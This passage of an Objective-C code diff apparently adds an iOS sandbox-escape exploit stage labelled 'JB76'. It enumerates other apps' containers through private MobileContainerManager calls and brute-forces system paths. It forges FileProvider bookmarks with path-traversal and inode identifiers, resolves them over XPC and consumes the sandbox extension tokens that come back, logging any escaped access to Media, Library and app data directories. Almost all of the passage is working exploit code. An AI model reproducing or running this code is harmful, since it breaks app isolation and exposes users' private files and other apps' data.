+                        getDomainsFnType getDomainsFn = (getDomainsFnType)dlsym(RTLD_DEFAULT, "objc_msgSend");
+                        if (getDomainsFn) {
+                            void (^handler)(NSArray *, NSError *) = ^(NSArray *domains, NSError *err) {
+                                fpDone = YES;
+                                log([NSString stringWithFormat:@"JB76: EE0b domains=%lu err=%@", (unsigned long)domains.count, err]);
+                                for (NSUInteger di = 0; di < domains.count && di < 10; di++) {
+                                    id dom = domains[di];
+                                    log([NSString stringWithFormat:@"JB76: EE0b dom[%lu]=%@", (unsigned long)di, dom]);
+                                }
+                                dispatch_semaphore_signal(fpSem);
+                            };
+                            getDomainsFn(fpManagerClass, allDomains, handler);
+                            dispatch_semaphore_wait(fpSem, dispatch_time(DISPATCH_TIME_NOW, 5 * NSEC_PER_SEC));
+                            if (!fpDone) log(@"JB76: EE0b getDomains TIMEOUT");
+                        }
+                    } else {
+                        log(@"JB76: EE0b getDomainsWithCompletionHandler: not available on class");
+                    }
+
+                    NSString *testPath = @"/private/var/mobile/Library/Mobile Documents";
+                    NSURL *testURL = [NSURL fileURLWithPath:testPath];
+                    NSError *bmErr = nil;
+                    NSData *bmData = [testURL bookmarkDataWithOptions:0 includingResourceValuesForKeys:nil relativeToURL:nil error:&bmErr];
+                    log([NSString stringWithFormat:@"JB76: EE0b bookmark data=%lu err=%@", (unsigned long)bmData.length, bmErr]);
+                    if (bmData) {
+                        BOOL stale = NO;
+                        NSError *resErr = nil;
+                        NSURL *resolved = [NSURL URLByResolvingBookmarkData:bmData options:0 relativeToURL:nil bookmarkDataIsStale:&stale error:&resErr];
+                        log([NSString stringWithFormat:@"JB76: EE0b resolved=%@ stale=%d err=%@", resolved, stale, resErr]);
+                        if (resolved) {
+                            BOOL accessible = [resolved startAccessingSecurityScopedResource];
+                            log([NSString stringWithFormat:@"JB76: EE0b startAccessing=%d", accessible]);
+                            NSError *listErr = nil;
+                            NSArray *contents = [[NSFileManager defaultManager] contentsOfDirectoryAtURL:resolved includingPropertiesForKeys:nil options:0 error:&listErr];
+                            log([NSString stringWithFormat:@"JB76: EE0b listing=%lu err=%@", (unsigned long)contents.count, listErr]);
+                            for (NSUInteger ci = 0; ci < contents.count && ci < 5; ci++) {
+                                log([NSString stringWithFormat:@"JB76: EE0b item[%lu]=%@", (unsigned long)ci, [contents[ci] lastPathComponent]]);
+                            }
+                            if (accessible) [resolved stopAccessingSecurityScopedResource];
+                        }
+                    }
+                } else {
+                    log(@"JB76: EE0b NSFileProviderManager class not found");
+                }
+
+                log(@"JB76: --- EE0c: MCM deep selector + direct path probe ---");
+
+                void *hMCM = dlopen("/System/Library/PrivateFrameworks/MobileContainerManager.framework/MobileContainerManager", RTLD_NOW);
+                log([NSString stringWithFormat:@"JB76: EE0c dlopen MCM=%p", hMCM]);
+
+                typedef id (*msgSendFn)(id, SEL, ...);
+                msgSendFn mcmMsgSend = (msgSendFn)dlsym(RTLD_DEFAULT, "objc_msgSend");
+
+                Class mcmContainerClass = NSClassFromString(@"MCMContainer");
+                Class mcmAppClass = NSClassFromString(@"MCMAppContainer");
+                Class mcmDataClass = NSClassFromString(@"MCMAppDataContainer");
+                Class mcmSharedClass = NSClassFromString(@"MCMSharedDataContainer");
+                Class mcmPluginClass = NSClassFromString(@"MCMPluginKitPluginDataContainer");
+                Class mcmSysClass = NSClassFromString(@"MCMSystemDataContainer");
+                log([NSString stringWithFormat:@"JB76: EE0c Base=%p App=%p Data=%p Shared=%p Plugin=%p Sys=%p",
+                      mcmContainerClass, mcmAppClass, mcmDataClass, mcmSharedClass, mcmPluginClass, mcmSysClass]);
+
+                NSString *myBundleId = [[NSBundle mainBundle] bundleIdentifier];
+
+                NSArray *classNames = @[@"MCMContainer", @"MCMAppContainer", @"MCMAppDataContainer",
+                                        @"MCMSharedDataContainer", @"MCMPluginKitPluginDataContainer",
+                                        @"MCMSystemDataContainer"];
+                NSArray *selNames = @[@"containerWithIdentifier:error:",
+                                      @"containerWithIdentifier:createIfNecessary:existed:error:",
+                                      @"allContainersWithError:",
+                                      @"enumerateContainersWithBlock:",
+                                      @"containerWithIdentifier:persona:error:",
+                                      @"_containerWithIdentifier:error:",
+                                      @"existingContainerWithIdentifier:error:",
+                                      @"tempContainerWithError:"];
+
+                for (NSString *cn in classNames) {
+                    Class cls = NSClassFromString(cn);
+                    if (!cls) continue;
+                    log([NSString stringWithFormat:@"JB76: EE0c --- %@ selectors ---", cn]);
+                    for (NSString *sn in selNames) {
+                        SEL sel = NSSelectorFromString(sn);
+                        BOOL hasIt = [cls respondsToSelector:sel];
+                        if (hasIt) {
+                            log([NSString stringWithFormat:@"JB76: EE0c %@ +%@ = YES", cn, sn]);
+                        }
+                    }
+                }
+
+                if (mcmAppClass && mcmMsgSend) {
+                    SEL allSel = NSSelectorFromString(@"allContainersWithError:");
+                    if ([mcmAppClass respondsToSelector:allSel]) {
+                        log(@"JB76: EE0c trying allContainersWithError: on MCMAppContainer");
+                        NSError *allErr = nil;
+                        typedef NSArray *(*allFn)(id, SEL, NSError **);
+                        allFn allCall = (allFn)mcmMsgSend;
+                        NSArray *allC = allCall(mcmAppClass, allSel, &allErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c ALL count=%lu err=%@", (unsigned long)allC.count, allErr]);
+                        for (NSUInteger ai = 0; ai < allC.count && ai < 20; ai++) {
+                            id c = allC[ai];
+                            log([NSString stringWithFormat:@"JB76: EE0c ALL[%lu]=%@", (unsigned long)ai, c]);
+                        }
+                    }
+
+                    SEL createSel = NSSelectorFromString(@"containerWithIdentifier:createIfNecessary:existed:error:");
+                    if ([mcmAppClass respondsToSelector:createSel]) {
+                        log(@"JB76: EE0c trying createIfNecessary variant");
+                        typedef id (*createFn)(id, SEL, NSString *, BOOL, BOOL *, NSError **);
+                        createFn createCall = (createFn)mcmMsgSend;
+                        BOOL existed = NO;
+                        NSError *crErr = nil;
+                        id crC = createCall(mcmAppClass, createSel, @"com.apple.mobilesafari", NO, &existed, &crErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c createIfNec safari=%@ existed=%d err=%@", crC, existed, crErr]);
+                    }
+
+                    SEL personaSel = NSSelectorFromString(@"containerWithIdentifier:persona:error:");
+                    if ([mcmAppClass respondsToSelector:personaSel]) {
+                        log(@"JB76: EE0c trying persona variant");
+                        typedef id (*personaFn)(id, SEL, NSString *, id, NSError **);
+                        personaFn personaCall = (personaFn)mcmMsgSend;
+                        NSError *pErr = nil;
+                        id pC = personaCall(mcmAppClass, personaSel, @"com.apple.mobilesafari", nil, &pErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c persona safari=%@ err=%@", pC, pErr]);
+                    }
+                }
+
+                if (mcmDataClass && mcmMsgSend) {
+                    SEL allSel = NSSelectorFromString(@"allContainersWithError:");
+                    if ([mcmDataClass respondsToSelector:allSel]) {
+                        log(@"JB76: EE0c trying allContainersWithError: on MCMAppDataContainer");
+                        NSError *allErr = nil;
+                        typedef NSArray *(*allFn)(id, SEL, NSError **);
+                        allFn allCall = (allFn)mcmMsgSend;
+                        NSArray *allD = allCall(mcmDataClass, allSel, &allErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c DATA ALL count=%lu err=%@", (unsigned long)allD.count, allErr]);
+                        for (NSUInteger di = 0; di < allD.count && di < 20; di++) {
+                            log([NSString stringWithFormat:@"JB76: EE0c DATA[%lu]=%@", (unsigned long)di, allD[di]]);
+                        }
+                    }
+                }
+
+                if (mcmSharedClass && mcmMsgSend) {
+                    SEL allSel = NSSelectorFromString(@"allContainersWithError:");
+                    if ([mcmSharedClass respondsToSelector:allSel]) {
+                        log(@"JB76: EE0c trying allContainersWithError: on MCMSharedDataContainer");
+                        NSError *allErr = nil;
+                        typedef NSArray *(*allFn)(id, SEL, NSError **);
+                        allFn allCall = (allFn)mcmMsgSend;
+                        NSArray *allS = allCall(mcmSharedClass, allSel, &allErr);
+                        log([NSString stringWithFormat:@"JB76: EE0c SHARED ALL count=%lu err=%@", (unsigned long)allS.count, allErr]);
+                        for (NSUInteger si = 0; si < allS.count && si < 20; si++) {
+                            log([NSString stringWithFormat:@"JB76: EE0c SHARED[%lu]=%@", (unsigned long)si, allS[si]]);
+                        }
+                    }
+                }
+
+                log(@"JB76: EE0c --- OWN container deep inspect ---");
+                if (mcmAppClass && mcmMsgSend) {
+                    typedef id (*cFn)(id, SEL, NSString *, NSError **);
+                    cFn cCall = (cFn)mcmMsgSend;
+                    NSError *ownErr = nil;
+                    SEL cSel = NSSelectorFromString(@"containerWithIdentifier:error:");
+                    id ownC = cCall(mcmAppClass, cSel, myBundleId, &ownErr);
+                    if (ownC) {
+                        SEL urlSel = NSSelectorFromString(@"url");
+                        if ([ownC respondsToSelector:urlSel]) {
+                            NSURL *u = [ownC performSelector:urlSel];
+                            log([NSString stringWithFormat:@"JB76: EE0c OWN BUNDLE=%@", u]);
+                        }
+                        SEL idSel = NSSelectorFromString(@"identifier");
+                        if ([ownC respondsToSelector:idSel]) {
+                            log([NSString stringWithFormat:@"JB76: EE0c OWN ID=%@", [ownC performSelector:idSel]]);
+                        }
+                        SEL uuidSel = NSSelectorFromString(@"uniqueIdentifier");
+                        if ([ownC respondsToSelector:uuidSel]) {
+                            log([NSString stringWithFormat:@"JB76: EE0c OWN UUID=%@", [ownC performSelector:uuidSel]]);
+                        }
+                        SEL infoSel = NSSelectorFromString(@"info");
+                        if ([ownC respondsToSelector:infoSel]) {
+                            log([NSString stringWithFormat:@"JB76: EE0c OWN INFO=%@", [ownC performSelector:infoSel]]);
+                        }
+                    }
+                }
+
+                log(@"JB76: EE0c --- Direct path brute-force ---");
+                NSFileManager *fm = [NSFileManager defaultManager];
+                NSArray *probePaths = @[
+                    @"/private/var/containers/Data/Application",
+                    @"/private/var/containers/Shared/SystemGroup",
+                    @"/private/var/containers/Data/System",
+                    @"/private/var/containers/Bundle/Application",
+                    @"/private/var/mobile/Containers/Data/Application",
+                    @"/private/var/mobile/Containers/Shared/AppGroup",
+                    @"/var/containers/Data/Application",
+                    @"/var/mobile/Containers/Data/Application",
+                    @"/private/var/mobile/Library/Caches"
+                ];
+                for (NSString *pp in probePaths) {
+                    BOOL isDir = NO;
+                    BOOL exists = [fm fileExistsAtPath:pp isDirectory:&isDir];
+                    NSError *lsErr = nil;
+                    NSArray *items = nil;
+                    if (exists && isDir) {
+                        items = [fm contentsOfDirectoryAtPath:pp error:&lsErr];
+                    }
+                    log([NSString stringWithFormat:@"JB76: EE0c path %@ ex=%d dir=%d items=%lu err=%@",
+                          pp, exists, isDir, (unsigned long)items.count, lsErr]);
+                    if (items.count > 0) {
+                        NSUInteger show = items.count > 8 ? 8 : items.count;
+                        for (NSUInteger pi = 0; pi < show; pi++) {
+                            log([NSString stringWithFormat:@"JB76: EE0c  [%lu]=%@", (unsigned long)pi, items[pi]]);
+                        }
+                        if (items.count > 8) {
+                            log([NSString stringWithFormat:@"JB76: EE0c  ...+%lu more", (unsigned long)(items.count - 8)]);
+                        }
+                    }
+                }
+            }
+
+            results[@"verdict"] = @"XPC_FAIL_timeout";
+            results[@"ee0_diag"] = ctrlErr ?: @"interrupted";
+            done(results); return;
+        }
+        log([NSString stringWithFormat:@"JB76: EE0 getVoiceShortcuts -> count=%@ err=%@", shortcutCount ?: @"nil", ctrlErr ?: @"none"]);
+        xpc_ok = YES;
+        results[@"ee0_xpc"] = @"connected";
+        results[@"ee0_shortcuts"] = shortcutCount ?: @(-1);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        log(@"JB76: --- EE1: Bookmark resolve for Mobile Documents ---");
+        NSString *ee1Path = @"/private/var/mobile/Library/Mobile Documents";
+        NSError *bmErr = nil;
+        NSURL *ee1URL = [NSURL fileURLWithPath:ee1Path];
+        NSData *ee1BM = [ee1URL bookmarkDataWithOptions:0 includingResourceValuesForKeys:nil relativeToURL:nil error:&bmErr];
+        if (!ee1BM.length) {
+            log([NSString stringWithFormat:@"JB76: EE1 bookmark failed: %@ %ld", bmErr.domain, (long)bmErr.code]);
+            log(@"JB76: EE1 trying fallback path /private/var/mobile");
+            ee1Path = @"/private/var/mobile";
+            ee1URL = [NSURL fileURLWithPath:ee1Path];
+            ee1BM = [ee1URL bookmarkDataWithOptions:0 includingResourceValuesForKeys:nil relativeToURL:nil error:&bmErr];
+        }
+        if (ee1BM.length) {
+            log([NSString stringWithFormat:@"JB76: EE1 bookmark built: %lu B for %@", (unsigned long)ee1BM.length, ee1Path]);
+            uint32_t fpType = 0;
+            NSData *fpRec = jb76_bm_record(ee1BM, 0x2070, &fpType);
+            if (fpRec) {
+                NSString *fpStr = [[NSString alloc] initWithData:fpRec encoding:NSUTF8StringEncoding];
+                log([NSString stringWithFormat:@"JB76: EE1 fp_id=%.200s type=0x%x", fpStr.UTF8String ?: "(binary)", fpType]);
+            } else {
+                log(@"JB76: EE1 no fp: identifier (key 0x2070) in bookmark");
+            }
+
+            struct stat stBefore;
+            BOOL beforeOK = (lstat(ee1Path.fileSystemRepresentation, &stBefore) == 0);
+            BOOL beforeRead = (access(ee1Path.fileSystemRepresentation, R_OK) == 0);
+            log([NSString stringWithFormat:@"JB76: EE1 BEFORE exists=%d readable=%d", beforeOK, beforeRead]);
+
+            __block NSData *ee1Scope = nil;
+            __block NSString *ee1Resolved = nil;
+            __block NSString *ee1Err = nil;
+            dispatch_semaphore_t sem1 = dispatch_semaphore_create(0);
+            [proxy resolveBookmarkData:ee1BM completion:^(FPSandboxingURLWrapper *w, NSData *bk, NSError *error) {
+                id wo = (id)w;
+                if (wo) {
+                    @try {
+                        ee1Scope = [wo valueForKey:@"scope"];
+                        ee1Resolved = [[wo valueForKey:@"url"] path];
+                    } @catch (NSException *ex) {
+                        ee1Err = [NSString stringWithFormat:@"KVC: %@", ex.reason];
+                    }
+                }
+                if (error) ee1Err = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
+                dispatch_semaphore_signal(sem1);
+            }];
+            BOOL t1 = dispatch_semaphore_wait(sem1, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0;
+            if (t1) {
+                log(@"JB76: EE1 resolveBookmarkData -> TIMEOUT");
+            } else {
+                log([NSString stringWithFormat:@"JB76: EE1 resolved=%@ scope=%luB err=%@",
+                     ee1Resolved ?: @"nil", (unsigned long)ee1Scope.length, ee1Err ?: @"none"]);
+                if (ee1Scope.length) {
+                    NSString *cls = jb76_token_class(ee1Scope);
+                    NSMutableData *scopeZ = [ee1Scope mutableCopy];
+                    char nul = 0;
+                    [scopeZ appendBytes:&nul length:1];
+                    int64_t handle = sandbox_extension_consume((const char *)scopeZ.bytes);
+                    log([NSString stringWithFormat:@"JB76: EE1 token_class=%@ consume=%lld", cls, handle]);
+                    BOOL afterRead = (access(ee1Path.fileSystemRepresentation, R_OK) == 0);
+                    BOOL afterWrite = (access(ee1Path.fileSystemRepresentation, W_OK) == 0);
+                    log([NSString stringWithFormat:@"JB76: EE1 AFTER readable=%d writable=%d", afterRead, afterWrite]);
+                    if (!beforeRead && afterRead) {
+                        log(@"JB76: EE1 >>> NEW ACCESS GAINED");
+                        any_grant = YES;
+                        ee1_grants++;
+                    }
+                    results[@"ee1_token"] = cls;
+                    results[@"ee1_handle"] = @(handle);
+                }
+            }
+        } else {
+            log([NSString stringWithFormat:@"JB76: EE1 all bookmark attempts failed: %@ %ld", bmErr.domain, (long)bmErr.code]);
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        log(@"JB76: --- EE2: Direct bookmark resolve for target paths ---");
+        NSArray *ee2Paths = @[
+            @"/private/var/mobile/Media",
+            @"/private/var/mobile/Containers",
+            @"/private/var/mobile/Library",
+            @"/private/var/mobile/Containers/Data/Application",
+        ];
+        for (NSString *tgtPath in ee2Paths) {
+            if (isr_stopped()) break;
+            BOOL bRead = (access(tgtPath.fileSystemRepresentation, R_OK) == 0);
+            struct stat stB;
+            BOOL bExists = (lstat(tgtPath.fileSystemRepresentation, &stB) == 0);
+            NSError *e2 = nil;
+            NSData *bm2 = [[NSURL fileURLWithPath:tgtPath] bookmarkDataWithOptions:0
+                            includingResourceValuesForKeys:nil relativeToURL:nil error:&e2];
+            if (!bm2.length) {
+                log([NSString stringWithFormat:@"JB76: EE2 %@ bookmark failed (exists=%d): %@ %ld",
+                     tgtPath, bExists, e2.domain, (long)e2.code]);
+                continue;
+            }
+            __block NSData *sc2 = nil;
+            __block NSString *url2 = nil;
+            __block NSString *err2 = nil;
+            dispatch_semaphore_t sem2 = dispatch_semaphore_create(0);
+            [proxy resolveBookmarkData:bm2 completion:^(FPSandboxingURLWrapper *w, NSData *bk, NSError *error) {
+                id wo = (id)w;
+                if (wo) {
+                    @try { sc2 = [wo valueForKey:@"scope"]; url2 = [[wo valueForKey:@"url"] path]; }
+                    @catch (NSException *ex) { err2 = ex.reason; }
+                }
+                if (error) err2 = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
+                dispatch_semaphore_signal(sem2);
+            }];
+            BOOL t2 = dispatch_semaphore_wait(sem2, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0;
+            if (t2) {
+                log([NSString stringWithFormat:@"JB76: EE2 %@ -> TIMEOUT", tgtPath]);
+                continue;
+            }
+            log([NSString stringWithFormat:@"JB76: EE2 %@ resolved=%@ scope=%luB err=%@",
+                 tgtPath, url2 ?: @"nil", (unsigned long)sc2.length, err2 ?: @"none"]);
+            if (sc2.length) {
+                NSString *cls2 = jb76_token_class(sc2);
+                NSMutableData *sz2 = [sc2 mutableCopy];
+                char nul = 0;
+                [sz2 appendBytes:&nul length:1];
+                int64_t h2 = sandbox_extension_consume((const char *)sz2.bytes);
+                BOOL afterR = (access(tgtPath.fileSystemRepresentation, R_OK) == 0);
+                BOOL afterW = (access(tgtPath.fileSystemRepresentation, W_OK) == 0);
+                log([NSString stringWithFormat:@"JB76: EE2 %@ token=%@ handle=%lld after_r=%d after_w=%d",
+                     tgtPath, cls2, h2, afterR, afterW]);
+                if (!bRead && afterR) {
+                    log([NSString stringWithFormat:@"JB76: EE2 >>> NEW ACCESS on %@", tgtPath]);
+                    any_grant = YES;
+                    ee2_grants++;
+                }
+            }
+        }
+        results[@"ee2_grants"] = @(ee2_grants);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        log(@"JB76: --- EE3: PhotosFileProvider path traversal ---");
+        NSString *carrierPath = @"/private/var/mobile/Library/Mobile Documents/com~apple~CloudDocs";
+        NSError *cErr = nil;
+        NSData *carrierBM = [[NSURL fileURLWithPath:carrierPath] bookmarkDataWithOptions:0
+                              includingResourceValuesForKeys:nil relativeToURL:nil error:&cErr];
+        if (!carrierBM.length) {
+            carrierPath = @"/private/var/mobile/Library/Mobile Documents";
+            carrierBM = [[NSURL fileURLWithPath:carrierPath] bookmarkDataWithOptions:0
+                          includingResourceValuesForKeys:nil relativeToURL:nil error:&cErr];
+        }
+        if (!carrierBM.length) {
+            carrierPath = @"/private/var/mobile";
+            carrierBM = [[NSURL fileURLWithPath:carrierPath] bookmarkDataWithOptions:0
+                          includingResourceValuesForKeys:nil relativeToURL:nil error:&cErr];
+        }
+        if (!carrierBM.length) {
+            log([NSString stringWithFormat:@"JB76: EE3 no carrier bookmark: %@ %ld", cErr.domain, (long)cErr.code]);
+        } else {
+            log([NSString stringWithFormat:@"JB76: EE3 carrier bookmark %luB from %@", (unsigned long)carrierBM.length, carrierPath]);
+            uint32_t fpType = 0;
+            NSData *fpRec = jb76_bm_record(carrierBM, 0x2070, &fpType);
+            NSString *fpStr = fpRec ? [[NSString alloc] initWithData:fpRec encoding:NSUTF8StringEncoding] : nil;
+            log([NSString stringWithFormat:@"JB76: EE3 original fp_id=%.200s", fpStr.UTF8String ?: "(none)"]);
+
+            NSString *blob = nil;
+            NSString *domain = nil;
+            if (fpStr.length) {
+                NSArray *parts = [fpStr componentsSeparatedByString:@"/"];
+                blob = (parts.count >= 2) ? parts[1] : nil;
+                domain = (parts.count >= 4) ? parts[3] : @"";
+                log([NSString stringWithFormat:@"JB76: EE3 blob=%.40s domain=%.40s", blob.UTF8String ?: "nil", domain.UTF8String]);
+            }
+            if (!blob) {
+                blob = @"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==";
+                domain = @"";
+                log(@"JB76: EE3 no fp: id found, using dummy blob");
+            }
+
+            NSArray *ee3Items = @[
+                @"../../../../../Media",
+                @"../../../../Data/Application",
+                @"../../../../../Library",
+                @"../../../../../Containers/Data/Application",
+            ];
+            NSArray *ee3Expected = @[
+                @"/private/var/mobile/Media",
+                @"/private/var/mobile/Containers/Data/Application",
+                @"/private/var/mobile/Library",
+                @"/private/var/mobile/Containers/Data/Application",
+            ];
+            for (NSUInteger ei = 0; ei < ee3Items.count; ei++) {
+                if (isr_stopped()) break;
+                NSString *item = ee3Items[ei];
+                NSString *expected = ee3Expected[ei];
+                NSString *newFPID = [NSString stringWithFormat:@"fp:/%@/com.apple.mobileslideshow.PhotosFileProvider/%@/%@", blob, domain, item];
+                log([NSString stringWithFormat:@"JB76: EE3 forging item=%@", item]);
+                NSData *forged = jb76_rebuild_key(carrierBM, 0x2070, [newFPID dataUsingEncoding:NSUTF8StringEncoding], 0x0101);
+                if (!forged) {
+                    log([NSString stringWithFormat:@"JB76: EE3 rebuild failed for item=%@", item]);
+                    continue;
+                }
+                log([NSString stringWithFormat:@"JB76: EE3 forged bookmark %luB", (unsigned long)forged.length]);
+
+                BOOL beforeR3 = (access(expected.fileSystemRepresentation, R_OK) == 0);
+
+                __block NSData *sc3 = nil;
+                __block NSString *url3 = nil;
+                __block NSString *err3 = nil;
+                dispatch_semaphore_t sem3 = dispatch_semaphore_create(0);
+                [proxy resolveBookmarkData:forged completion:^(FPSandboxingURLWrapper *w, NSData *bk, NSError *error) {
+                    id wo = (id)w;
+                    if (wo) {
+                        @try { sc3 = [wo valueForKey:@"scope"]; url3 = [[wo valueForKey:@"url"] path]; }
+                        @catch (NSException *ex) { err3 = ex.reason; }
+                    }
+                    if (error) err3 = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
+                    dispatch_semaphore_signal(sem3);
+                }];
+                BOOL t3 = dispatch_semaphore_wait(sem3, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0;
+                if (t3) {
+                    log([NSString stringWithFormat:@"JB76: EE3 %@ -> TIMEOUT", item]);
+                    continue;
+                }
+                log([NSString stringWithFormat:@"JB76: EE3 item=%@ resolved=%@ scope=%luB err=%@",
+                     item, url3 ?: @"nil", (unsigned long)sc3.length, err3 ?: @"none"]);
+                if (sc3.length) {
+                    NSString *cls3 = jb76_token_class(sc3);
+                    NSMutableData *sz3 = [sc3 mutableCopy];
+                    char nul = 0;
+                    [sz3 appendBytes:&nul length:1];
+                    int64_t h3 = sandbox_extension_consume((const char *)sz3.bytes);
+                    BOOL afterR3 = (access(expected.fileSystemRepresentation, R_OK) == 0);
+                    BOOL afterW3 = (access(expected.fileSystemRepresentation, W_OK) == 0);
+                    log([NSString stringWithFormat:@"JB76: EE3 token=%@ handle=%lld r=%d w=%d (was r=%d)",
+                         cls3, h3, afterR3, afterW3, beforeR3]);
+                    if (!beforeR3 && afterR3) {
+                        log([NSString stringWithFormat:@"JB76: EE3 >>> ESCAPED to %@", expected]);
+                        any_escape = YES;
+                        ee3_grants++;
+                    }
+                    if (afterR3) {
+                        DIR *d3 = opendir(expected.fileSystemRepresentation);
+                        if (d3) {
+                            int cnt = 0;
+                            struct dirent *de;
+                            while ((de = readdir(d3)) && cnt < 5) {
+                                if (!strcmp(de->d_name, ".") || !strcmp(de->d_name, "..")) continue;
+                                log([NSString stringWithFormat:@"JB76: EE3   entry: %s", de->d_name]);
+                                cnt++;
+                            }
+                            closedir(d3);
+                            log([NSString stringWithFormat:@"JB76: EE3   (showed %d entries)", cnt]);
+                        }
+                    }
+                }
+            }
+
+            if (!isr_stopped()) {
+                log(@"JB76: EE3 also trying LocalStorage fid= via forged bookmark");
+                NSString *lsFPID = [NSString stringWithFormat:@"fp:/%@/com.apple.FileProvider.LocalStorage//fid=2", blob];
+                NSData *forgedLS = jb76_rebuild_key(carrierBM, 0x2070, [lsFPID dataUsingEncoding:NSUTF8StringEncoding], 0x0101);
+                if (forgedLS) {
+                    __block NSData *scLS = nil;
+                    __block NSString *urlLS = nil;
+                    __block NSString *errLS = nil;
+                    dispatch_semaphore_t semLS = dispatch_semaphore_create(0);
+                    [proxy resolveBookmarkData:forgedLS completion:^(FPSandboxingURLWrapper *w, NSData *bk, NSError *error) {
+                        id wo = (id)w;
+                        if (wo) {
+                            @try { scLS = [wo valueForKey:@"scope"]; urlLS = [[wo valueForKey:@"url"] path]; }
+                            @catch (NSException *ex) { errLS = ex.reason; }
+                        }
+                        if (error) errLS = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
+                        dispatch_semaphore_signal(semLS);
+                    }];
+                    dispatch_semaphore_wait(semLS, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC));
+                    log([NSString stringWithFormat:@"JB76: EE3 LocalStorage fid=2 resolved=%@ scope=%luB err=%@",
+                         urlLS ?: @"nil", (unsigned long)scLS.length, errLS ?: @"none"]);
+                    if (scLS.length && urlLS) {
+                        NSMutableData *szLS = [scLS mutableCopy];
+                        char nul = 0;
+                        [szLS appendBytes:&nul length:1];
+                        int64_t hLS = sandbox_extension_consume((const char *)szLS.bytes);
+                        BOOL rLS = (access(urlLS.fileSystemRepresentation, R_OK) == 0);
+                        log([NSString stringWithFormat:@"JB76: EE3 fid=2 handle=%lld r=%d path=%@", hLS, rLS, urlLS]);
+                    }
+                }
+            }
+        }
+        results[@"ee3_grants"] = @(ee3_grants);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        log(@"JB76: --- EE4: fsgetpath inode sweep ---");
+        struct statfs sfs;
+        int sfr = statfs("/private/var/mobile", &sfs);
+        if (sfr != 0) {
+            log([NSString stringWithFormat:@"JB76: EE4 statfs failed errno=%d", errno]);
+        } else {
+            log([NSString stringWithFormat:@"JB76: EE4 fsid=%d.%d", sfs.f_fsid.val[0], sfs.f_fsid.val[1]]);
+            char pathbuf[1024];
+            int resolved_count = 0;
+            int hidden_count = 0;
+            for (unsigned long long ino = 1; ino <= 500 && !isr_stopped(); ino++) {
+                long ret = syscall(SYS_fsgetpath, pathbuf, sizeof(pathbuf), &sfs.f_fsid, ino);
+                if (ret < 0) continue;
+                resolved_count++;
+                NSString *inoPath = @(pathbuf);
+                BOOL accessible = (access(inoPath.fileSystemRepresentation, R_OK) == 0);
+                if (!accessible) hidden_count++;
+                if (ino <= 10 || !accessible) {
+                    log([NSString stringWithFormat:@"JB76: EE4 ino=%llu path=%@ access=%d", ino, inoPath, accessible]);
+                }
+            }
+            log([NSString stringWithFormat:@"JB76: EE4 sweep: %d resolved, %d hidden", resolved_count, hidden_count]);
+            ee4_resolved = resolved_count;
+
+            if (carrierBM.length && !isr_stopped() && hidden_count > 0) {
+                log(@"JB76: EE4 trying fid= grants for hidden paths");
+                uint32_t fpT = 0;
+                NSData *fpR = jb76_bm_record(carrierBM, 0x2070, &fpT);
+                NSString *fpS = fpR ? [[NSString alloc] initWithData:fpR encoding:NSUTF8StringEncoding] : nil;
+                NSArray *fpParts = fpS ? [fpS componentsSeparatedByString:@"/"] : @[];
+                NSString *fBlob = (fpParts.count >= 2) ? fpParts[1] : @"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==";
+
+                unsigned long long testInodes[] = {2, 3, 4, 5, 10, 50, 100};
+                for (int ti = 0; ti < 7 && !isr_stopped(); ti++) {
+                    unsigned long long tino = testInodes[ti];
+                    NSString *fidFPID = [NSString stringWithFormat:@"fp:/%@/com.apple.FileProvider.LocalStorage//fid=%llu", fBlob, tino];
+                    NSData *fidBM = jb76_rebuild_key(carrierBM, 0x2070, [fidFPID dataUsingEncoding:NSUTF8StringEncoding], 0x0101);
+                    if (!fidBM) continue;
+                    __block NSData *scF = nil;
+                    __block NSString *urlF = nil;
+                    __block NSString *errF = nil;
+                    dispatch_semaphore_t semF = dispatch_semaphore_create(0);
+                    [proxy resolveBookmarkData:fidBM completion:^(FPSandboxingURLWrapper *w, NSData *bk, NSError *error) {
+                        id wo = (id)w;
+                        if (wo) {
+                            @try { scF = [wo valueForKey:@"scope"]; urlF = [[wo valueForKey:@"url"] path]; }
+                            @catch (NSException *ex) { errF = ex.reason; }
+                        }
+                        if (error) errF = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
+                        dispatch_semaphore_signal(semF);
+                    }];
+                    BOOL tF = dispatch_semaphore_wait(semF, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0;
+                    if (tF) {
+                        log([NSString stringWithFormat:@"JB76: EE4 fid=%llu -> TIMEOUT", tino]);
+                        continue;
+                    }
+                    log([NSString stringWithFormat:@"JB76: EE4 fid=%llu resolved=%@ scope=%luB err=%@",
+                         tino, urlF ?: @"nil", (unsigned long)scF.length, errF ?: @"none"]);
+                    if (scF.length && urlF) {
+                        NSString *clsF = jb76_token_class(scF);
+                        NSMutableData *szF = [scF mutableCopy];
+                        char nul = 0;
+                        [szF appendBytes:&nul length:1];
+                        int64_t hF = sandbox_extension_consume((const char *)szF.bytes);
+                        BOOL rF = (access(urlF.fileSystemRepresentation, R_OK) == 0);
+                        BOOL wF = (access(urlF.fileSystemRepresentation, W_OK) == 0);
+                        log([NSString stringWithFormat:@"JB76: EE4 fid=%llu token=%@ handle=%lld r=%d w=%d path=%@",
